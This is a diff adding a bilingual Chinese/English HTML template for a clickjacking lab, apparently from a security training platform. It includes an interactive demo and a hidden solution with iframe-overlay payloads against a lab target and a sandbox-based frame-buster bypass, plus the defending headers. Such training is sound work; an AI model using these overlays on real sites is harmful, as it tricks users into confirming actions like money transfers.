@@ -1,0 +1,224 @@
+{% extends "base.html" %}
+{% block title %}点击劫持 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <div class="lab-description">
+      <div class="lang-content" data-lang="es">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mb-2">
+          转账服务器没有包含针对 iframe 的保护头。
+          攻击者将一个透明度为零的转账表单覆盖在一个诱饵按钮上。
+          受害者以为点击的是无害的东西，但实际上却确认了转账。
+        </p>
+      </div>
+      <div class="lang-content" data-lang="en" style="display:none">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mb-2">
+          The transfer server includes no framing protection headers.
+          An attacker overlays the transfer form at zero opacity over a decoy button.
+          The victim thinks they click something harmless, but they actually confirm the transfer.
+        </p>
+      </div>
+    </div>
+  </div>
+
+  {% if difficulty == 'hard' %}
+  <div class="hl-card mb-4">
+    <div class="text-xs font-semibold mb-2" style="color:var(--hl-primary)">
+      <span class="lang-content" data-lang="es">已启用的保护措施</span>
+      <span class="lang-content" data-lang="en" style="display:none">Protection active</span>
+    </div>
+    <p class="text-sm text-gray-500 font-mono">
+      X-Frame-Options: DENY<br>
+      Content-Security-Policy: frame-ancestors 'none'
+    </p>
+    <p class="text-xs text-gray-500 mt-2">
+      <span class="lang-content" data-lang="es">服务器头已阻止 iframe 加载。在现代浏览器中没有绕过方法。</span>
+      <span class="lang-content" data-lang="en" style="display:none">The iframe is blocked by server headers. No bypass exists in modern browsers.</span>
+    </p>
+  </div>
+  {% else %}
+  <div class="hl-card mb-4">
+    <div class="flex items-center justify-between mb-3">
+      <h2 class="text-sm font-semibold" style="color:var(--hl-primary)">
+        <span class="lang-content" data-lang="es">演示 — 攻击者页面</span>
+        <span class="lang-content" data-lang="en" style="display:none">Demo — attacker page</span>
+      </h2>
+      <div class="flex items-center gap-3">
+        <span class="text-xs text-gray-500">
+          <span class="lang-content" data-lang="es">iframe 透明度：</span>
+          <span class="lang-content" data-lang="en" style="display:none">iframe opacity:</span>
+        </span>
+        <input type="range" id="opacity-slider" min="0" max="100" value="15"
+               class="w-28 accent-green-500" oninput="updateOpacity(this.value)">
+        <span id="opacity-label" class="text-xs font-mono text-gray-400 w-8">15%</span>
+      </div>
+    </div>
+
+    <div class="text-xs text-gray-500 mb-3 font-mono">
+      <span class="lang-content" data-lang="es">受害者视图：移动滑块以显示覆盖的 iframe</span>
+      <span class="lang-content" data-lang="en" style="display:none">Victim view: move the slider to reveal the overlaid iframe</span>
+    </div>
+
+    <!-- 攻击者页面模拟 -->
+    <div style="background:#1a1a2e;border-radius:8px;padding:24px;overflow:hidden">
+      <div class="text-xs text-gray-500 mb-3 font-mono">attacker-page.html</div>
+      <div id="demo-outer" style="position:relative;width:100%;max-width:480px;height:180px;margin:0 auto;user-select:none">
+        <!-- 诱饵内容（z-index 1，始终可见） -->
+        <div style="position:absolute;top:0;left:0;width:100%;height:100%;z-index:1;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:12px">
+          <p style="color:#f59e0b;font-size:13px;font-weight:600;">
+            <span class="lang-content" data-lang="es">恭喜你获奖了！</span>
+            <span class="lang-content" data-lang="en" style="display:none">You won a prize!</span>
+          </p>
+          <button style="background:#f59e0b;color:#000;font-weight:700;padding:10px 28px;border-radius:6px;border:none;font-size:13px;cursor:pointer">
+            <span class="lang-content" data-lang="es">领取奖品</span>
+            <span class="lang-content" data-lang="en" style="display:none">CLAIM PRIZE</span>
+          </button>
+        </div>
+        <!-- 受害者 iframe（z-index 2，默认透明） -->
+        <iframe id="victim-frame"
+                src="/clickjacking/transfer"
+                sandbox="allow-forms allow-scripts"
+                style="position:absolute;top:0;left:0;width:100%;height:100%;border:none;z-index:2;opacity:0.15;pointer-events:none"
+                title="transfer-frame">
+        </iframe>
+      </div>
+      <div class="text-center mt-3">
+        <button onclick="toggleAttack()" id="toggle-btn"
+                class="text-xs px-3 py-1.5 rounded font-mono"
+                style="background:rgba(239,68,68,.15);color:#f87171;border:1px solid rgba(239,68,68,.3)">
+          <span class="lang-content" data-lang="es">激活攻击（pointer-events: all）</span>
+          <span class="lang-content" data-lang="en" style="display:none">Activate attack (pointer-events: all)</span>
+        </button>
+      </div>
+    </div>
+    <p class="text-xs text-gray-500 mt-3">
+      <span class="lang-content" data-lang="es">
+        攻击激活后，点击“领取奖品”——实际上你是在点击 iframe 内的转账按钮。
+      </span>
+      <span class="lang-content" data-lang="en" style="display:none">
+        With the attack activated, click "CLAIM PRIZE" — you are actually clicking the transfer button inside the iframe.
+      </span>
+    </p>
+  </div>
+  {% endif %}
+
+  <div class="hl-card">
+    <h3 class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)">
+      <span class="lang-content" data-lang="es">目标</span>
+      <span class="lang-content" data-lang="en" style="display:none">Objectives</span>
+    </h3>
+    <ul class="text-sm text-gray-600 dark:text-gray-400 ml-4 list-disc space-y-1">
+      <li>
+        <span class="lang-content" data-lang="es">激活攻击并在不点击真实按钮的情况下执行转账。</span>
+        <span class="lang-content" data-lang="en" style="display:none">Activate the attack and execute the transfer without clicking the real button.</span>
+      </li>
+      <li>
+        <span class="lang-content" data-lang="es">中等难度：理解为什么 <code>sandbox="allow-forms allow-scripts"</code> 可以破解帧破坏脚本。</span>
+        <span class="lang-content" data-lang="en" style="display:none">Medium: understand why <code>sandbox="allow-forms allow-scripts"</code> defeats the frame-buster JS.</span>
+      </li>
+      <li>
+        <span class="lang-content" data-lang="es">困难难度：确认 <code>X-Frame-Options: DENY</code> + <code>frame-ancestors</code> 完全阻止了 iframe 加载。</span>
+        <span class="lang-content" data-lang="en" style="display:none">Hard: confirm that <code>X-Frame-Options: DENY</code> + <code>frame-ancestors</code> fully block the iframe.</span>
+      </li>
+    </ul>
+  </div>
+</div>
+
+<script>
+function updateOpacity(val) {
+  document.getElementById('opacity-label').textContent = val + '%';
+  const f = document.getElementById('victim-frame');
+  if (f) f.style.opacity = val / 100;
+}
+
+function toggleAttack() {
+  const f = document.getElementById('victim-frame');
+  const btn = document.getElementById('toggle-btn');
+  if (!f) return;
+  const active = f.style.pointerEvents === 'all';
+  if (active) {
+    f.style.pointerEvents = 'none';
+    btn.style.background = 'rgba(239,68,68,.15)';
+    btn.style.color = '#f87171';
+  } else {
+    f.style.pointerEvents = 'all';
+    f.style.opacity = '0.92';
+    document.getElementById('opacity-slider').value = 92;
+    document.getElementById('opacity-label').textContent = '92%';
+    btn.style.background = 'rgba(34,197,94,.15)';
+    btn.style.color = '#4ade80';
+  }
+}
+</script>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单 — 无保护</h3>
+    <p>转账页面没有发送任何帧头。任何站点都可以将其嵌入到 iframe 中。</p>
+    <ol>
+      <li>创建一个 HTML 页面，将透明的 iframe 覆盖在诱饵按钮上：
+        <pre>&lt;div style="position:relative;width:500px;height:200px"&gt;
+  &lt;button style="position:absolute;top:60px;left:120px;z-index:1"&gt;领取奖品&lt;/button&gt;
+  &lt;iframe src="http://{{ target_ip }}/clickjacking/transfer"
+          style="position:absolute;top:0;left:0;width:100%;height:100%;
+                 opacity:0.01;z-index:2"&gt;&lt;/iframe&gt;
+&lt;/div&gt;</pre>
+      </li>
+      <li>受害者以为点击的是诱饵按钮，但点击事件实际上落在了 iframe 上。</li>
+      <li>转账使用受害者活动的会话进行确认。</li>
+    </ol>
+
+    <h3>中等 — 帧破坏 JS</h3>
+    <p>页面中包含：<code>if (top !== self) top.location = self.location;</code><br>
+    这个脚本试图将用户重定向出 iframe。绕过方法：<code>sandbox</code> 属性没有包含 <code>allow-top-navigation</code>，这阻止了 JS 导航父窗口。</p>
+    <pre>&lt;iframe src="http://{{ target_ip }}/clickjacking/transfer"
+        sandbox="allow-forms allow-scripts"
+        style="opacity:0.01;position:absolute;..." &gt;&lt;/iframe&gt;</pre>
+    <p>使用 <code>sandbox="allow-forms allow-scripts"</code>，脚本可以运行，但无法更改 <code>top.location</code>。</p>
+
+    <h3>困难 — 保护头</h3>
+    <p>服务器发送：</p>
+    <pre>X-Frame-Options: DENY
+Content-Security-Policy: frame-ancestors 'none'</pre>
+    <p>无论来源如何，浏览器都拒绝在 iframe 中加载该页面。在现代浏览器中没有绕过方法。攻击者必须寻找替代的攻击向量（XSS、CSRF）。</p>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">浏览器</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>Easy — No protection</h3>
+    <p>The transfer page sends no framing headers. Any site can embed it in an iframe.</p>
+    <ol>
+      <li>Create an HTML page with the transparent iframe overlaid on a decoy button:
+        <pre>&lt;div style="position:relative;width:500px;height:200px"&gt;
+  &lt;button style="position:absolute;top:60px;left:120px;z-index:1"&gt;CLAIM PRIZE&lt;/button&gt;
+  &lt;iframe src="http://{{ target_ip }}/clickjacking/transfer"
+          style="position:absolute;top:0;left:0;width:100%;height:100%;
+                 opacity:0.01;z-index:2"&gt;&lt;/iframe&gt;
+&lt;/div&gt;</pre>
+      </li>
+      <li>The victim thinks they click the decoy button, but the click reaches the iframe.</li>
+      <li>The transfer is confirmed using the victim's active session.</li>
+    </ol>
+
+    <h3>Medium — Frame-buster JS</h3>
+    <p>The page includes: <code>if (top !== self) top.location = self.location;</code><br>
+    This script tries to redirect the user out of the iframe. Bypass: the <code>sandbox</code> attribute without <code>allow-top-navigation</code> prevents the JS from navigating the parent window.</p>
+    <pre>&lt;iframe src="http://{{ target_ip }}/clickjacking/transfer"
+        sandbox="allow-forms allow-scripts"
+        style="opacity:0.01;position:absolute;..." &gt;&lt;/iframe&gt;</pre>
+    <p>With <code>sandbox="allow-forms allow-scripts"</code> the script runs but cannot change <code>top.location</code>.</p>
+
+    <h3>Hard — Protection headers</h3>
+    <p>The server sends:</p>
+    <pre>X-Frame-Options: DENY
+Content-Security-Policy: frame-ancestors 'none'</pre>
+    <p>The browser refuses to load the page in any iframe regardless of origin. No bypass exists in modern browsers. The attacker must find an alternative vector (XSS, CSRF).</p>
+
+    <h3>Tools</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">browser</span></div>
+  </div>
+</div>
+{% endblock %}
